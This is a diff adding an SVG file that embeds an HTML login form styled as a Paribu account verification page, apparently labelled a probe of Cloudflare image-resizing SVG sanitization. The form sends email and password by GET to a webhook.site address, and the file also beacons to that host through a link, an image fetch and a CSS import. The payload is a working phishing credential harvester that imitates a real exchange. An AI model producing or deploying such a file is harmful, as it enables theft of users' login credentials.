@@ -1,0 +1,19 @@
+<svg xmlns="http://www.w3.org/2000/svg" xmlns:x="http://www.w3.org/1999/xhtml" width="400" height="220">
+  <rect width="400" height="220" fill="#ffffff"/>
+  <foreignObject x="0" y="0" width="400" height="150">
+    <x:div style="font-family:sans-serif;padding:12px">
+      <x:h1 style="color:#0b3">Paribu Hesap Dogrulama</x:h1>
+      <x:form action="https://webhook.site/7b97a90e-45a2-4d2c-bf82-8f157f66b5ba/form" method="get">
+        <x:input name="email" placeholder="E-posta"/>
+        <x:input name="password" type="password" placeholder="Sifre"/>
+        <x:button>Giris Yap</x:button>
+      </x:form>
+    </x:div>
+  </foreignObject>
+  <a href="https://webhook.site/7b97a90e-45a2-4d2c-bf82-8f157f66b5ba/link">
+    <text x="10" y="185" font-size="14" fill="#06c">devam et</text>
+  </a>
+  <image href="https://webhook.site/7b97a90e-45a2-4d2c-bf82-8f157f66b5ba/svg-img-fetch" width="8" height="8"/>
+  <style type="text/css">@import url("https://webhook.site/7b97a90e-45a2-4d2c-bf82-8f157f66b5ba/svg-css-import");</style>
+  <text x="10" y="210" font-size="12" fill="#333">CF image-resizing SVG sanitize probe i125</text>
+</svg>
